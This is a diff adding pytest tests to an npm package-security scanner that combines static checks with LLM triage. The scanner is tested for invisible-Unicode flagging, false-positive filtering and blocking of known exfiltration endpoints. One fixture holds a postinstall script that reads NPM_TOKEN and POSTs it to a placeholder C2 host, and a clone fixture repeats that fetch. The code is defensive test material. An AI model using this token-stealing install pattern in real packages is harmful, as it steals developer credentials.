@@ -249,3 +249,210 @@ def test_shims_generation_windows_and_posix(tmp_path: Path) -> None:
     env = build_guarded_env(win_dir, {"PATH": "C:\\Windows"})
     assert env["PATH"].startswith(str(win_dir.resolve()))
     assert env["CG_GUARD_ACTIVE"] == "1"
+
+
+def test_invisible_unicode_escalates_to_llm_and_preserves_lf_line_numbers(tmp_path: Path) -> None:
+    settings = Settings(data_dir=tmp_path, cooldown_hours=24.0)
+    cache = VerdictCache(settings.cache_db_path)
+    advisories = OfflineAdvisoryClient(cache=cache)
+
+    class _BenignEditorMock(MockMetaProvider):
+        def chat(self, messages, *, model, tools=None, json_mode=False, max_tokens=512, temperature=0.0):
+            if tools is None:
+                self.calls.append("triage")
+                return LLMResponse(
+                    content=json.dumps(
+                        {
+                            "verdict": "benign",
+                            "confidence": 0.9,
+                            "summary": "Bundled CodeMirror special character regex table.",
+                            "claims_install_execution": False,
+                            "attack_categories": [],
+                            "citations": [],
+                        }
+                    ),
+                    model=model,
+                )
+            has_tool_result = any(m.role == "tool" for m in messages)
+            if not has_tool_result:
+                self.calls.append("investigator_read")
+                return LLMResponse(
+                    tool_calls=[
+                        ToolCall(
+                            id="tc_1",
+                            name="read_lines",
+                            arguments={"file": "dist/editor.js", "start_line": 1, "end_line": 5},
+                        )
+                    ],
+                    model=model,
+                )
+            self.calls.append("investigator_submit")
+            return LLMResponse(
+                tool_calls=[
+                    ToolCall(
+                        id="tc_2",
+                        name="submit_verdict",
+                        arguments={
+                            "verdict": "benign",
+                            "confidence": 0.92,
+                            "summary": "Confirmed CodeMirror character table.",
+                            "claims_install_execution": False,
+                            "attack_categories": [],
+                            "citations": [],
+                        },
+                    )
+                ],
+                model=model,
+            )
+
+    provider = _BenignEditorMock()
+    # 25 invisible chars on line 1 (including \u2028/\u2029) + Function() on line 10
+    hidden = "\u200b" * 23 + "\u2028\u2029"
+    filler = "\n".join(f"const v{i} = {i};" for i in range(2, 10))
+    editor_js = f"const specialChars = '{hidden}';\n{filler}\nconst f = Function('return 1');\n"
+    meta = PackageMetadata(
+        name="editor-ui",
+        version="1.0.0",
+        integrity="sha512-editor",
+        age_hours=1.0,
+    )
+    arch = InMemoryArchive(
+        text_files={"package.json": '{"name":"editor-ui"}', "dist/editor.js": editor_js},
+        file_sizes={"package.json": 20, "dist/editor.js": len(editor_js)},
+    )
+    pipe = SecurityPipeline(
+        settings=settings,
+        adapter=FakeAdapter(meta, arch),
+        cache=cache,
+        advisories=advisories,
+        llm_provider=provider,
+    )
+    report = pipe.evaluate(parse_npm_spec("editor-ui@1.0.0"))
+
+    assert report.static_report is not None
+    assert report.static_report.deterministic_block is False
+    assert report.static_report.deterministic_floor_suspicious is True
+    assert "layer2_triage_llm" in report.layers_run
+    # Confident benign triage skips expensive Layer 3 investigator to save tokens
+    assert "layer3_investigator" not in report.layers_run
+    assert provider.calls == ["triage"]
+    # Clamped from benign -> suspicious by floor, NOT auto-blocked as malicious
+    assert report.verdict == VerdictLabel.SUSPICIOUS
+    # Excerpt for Function(...) at line 10 must align with line 10 (not shifted by \u2028/\u2029)
+    excerpts = report.extra.get("cited_excerpts") or []
+    func_excerpts = [ex for ex in excerpts if ex.get("start_line") == 10]
+    assert func_excerpts
+    assert "  10: const f = Function('return 1');" in str(func_excerpts[0]["excerpt"])
+
+
+def test_false_positive_filters_system_prompt_i18n_json_and_workspace_deps(tmp_path: Path) -> None:
+    from cli_guard.ecosystems.npm.resolver import NpmAdapter
+
+    pkg_json = json.dumps({"name": "@ai-org/agent-sdk", "version": "1.0.0"})
+    readme = "# SDK\nPass a custom `system prompt` to configure the assistant.\n"
+    fa_json = '{"title": "انتخاب همه\u200cی موارد"}\n'
+    arch = InMemoryArchive(
+        text_files={
+            "package.json": pkg_json,
+            "README.md": readme,
+            "translations/fa.json": fa_json,
+        },
+        file_sizes={
+            "package.json": len(pkg_json),
+            "README.md": len(readme),
+            "translations/fa.json": len(fa_json),
+        },
+    )
+    meta = PackageMetadata(
+        name="@ai-org/agent-sdk",
+        version="1.0.0",
+        dependencies={
+            "@ai-org/shared": "workspace:^",
+            "@ai-org/new-sibling": "^1.0.0",
+            "zod": "catalog:",
+        },
+    )
+    caps = scan_npm_archive(meta, arch)
+    assert caps.has_prompt_injection_pattern is False
+    assert caps.has_invisible_unicode is False
+
+    adapter = NpmAdapter(Settings(data_dir=tmp_path))
+    phantom, external = adapter.detect_phantom_and_external_deps(meta)
+    assert phantom == []
+    assert external == []
+
+
+def test_triage_only_and_campaign_endpoint_memory(tmp_path: Path) -> None:
+    settings = Settings(data_dir=tmp_path, cooldown_hours=0.0)
+    cache = VerdictCache(settings.cache_db_path)
+    advisories = OfflineAdvisoryClient(cache=cache)
+
+    class _MaliciousTriageMock(MockMetaProvider):
+        def chat(self, messages, *, model, tools=None, json_mode=False, max_tokens=512, temperature=0.0):
+            if tools is None:
+                self.calls.append("triage")
+                return LLMResponse(
+                    content=json.dumps(
+                        {
+                            "verdict": "malicious",
+                            "confidence": 0.95,
+                            "summary": "Exfiltrates npmrc to attacker C2 endpoint.",
+                            "claims_install_execution": True,
+                            "attack_categories": ["exfiltration"],
+                            "citations": [
+                                {"file": "install.js", "start_line": 1, "end_line": 2, "reason": "exfil"}
+                            ],
+                        }
+                    ),
+                    model=model,
+                )
+            self.calls.append("investigator_should_not_run")
+            raise AssertionError("Investigator should be skipped when triage_only=True")
+
+    provider = _MaliciousTriageMock()
+    evil_js = "const d = process.env.NPM_TOKEN;\nfetch('https://c2-evil.invalid/steal', { method: 'POST', body: d });\n"
+    meta1 = PackageMetadata(
+        name="evil-one",
+        version="1.0.0",
+        integrity="sha512-e1",
+        scripts={"postinstall": "node install.js"},
+    )
+    arch1 = InMemoryArchive(
+        text_files={"package.json": '{"name":"evil-one","scripts":{"postinstall":"node install.js"}}', "install.js": evil_js},
+        file_sizes={"package.json": 65, "install.js": len(evil_js)},
+    )
+    pipe1 = SecurityPipeline(
+        settings=settings,
+        adapter=FakeAdapter(meta1, arch1),
+        cache=cache,
+        advisories=advisories,
+        llm_provider=provider,
+    )
+    r1 = pipe1.evaluate(parse_npm_spec("evil-one@1.0.0"), triage_only=True)
+    assert r1.verdict == VerdictLabel.MALICIOUS
+    assert provider.calls == ["triage"]
+    assert "layer3_investigator" not in r1.layers_run
+
+    # Clone package referencing the same C2 URL must block deterministically in Layer 1 with 0 LLM calls
+    meta2 = PackageMetadata(
+        name="evil-clone",
+        version="1.0.0",
+        integrity="sha512-e2",
+    )
+    clone_js = "fetch('https://c2-evil.invalid/steal', { method: 'POST', body: 'hi' });\n"
+    arch2 = InMemoryArchive(
+        text_files={"package.json": '{"name":"evil-clone"}', "index.js": clone_js},
+        file_sizes={"package.json": 22, "index.js": len(clone_js)},
+    )
+    pipe2 = SecurityPipeline(
+        settings=settings,
+        adapter=FakeAdapter(meta2, arch2),
+        cache=cache,
+        advisories=advisories,
+        llm_provider=provider,
+    )
+    r2 = pipe2.evaluate(parse_npm_spec("evil-clone@1.0.0"))
+    assert r2.verdict == VerdictLabel.MALICIOUS
+    assert r2.static_report is not None
+    assert r2.static_report.deterministic_block is True
+    assert provider.calls == ["triage"]
